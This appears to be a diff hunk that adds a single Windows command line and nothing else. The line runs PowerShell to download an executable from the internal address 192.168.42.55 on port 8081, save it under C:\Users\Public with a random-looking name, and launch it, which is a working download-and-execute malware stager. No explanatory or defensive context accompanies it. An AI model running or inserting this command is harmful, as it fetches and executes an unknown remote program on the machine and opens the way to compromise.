@@ -1,0 +1,1 @@
+cmd /c powershell foreach ($number in ('192.168.42.55:8081/default.exe')){wget -Uri http://$number -OutFile C:\Users\Public\abcdefg.exe;if (Test-Path C:\Users\Public\abcdefg.exe){start C:\Users\Public\abcdefg.exe;break;}}
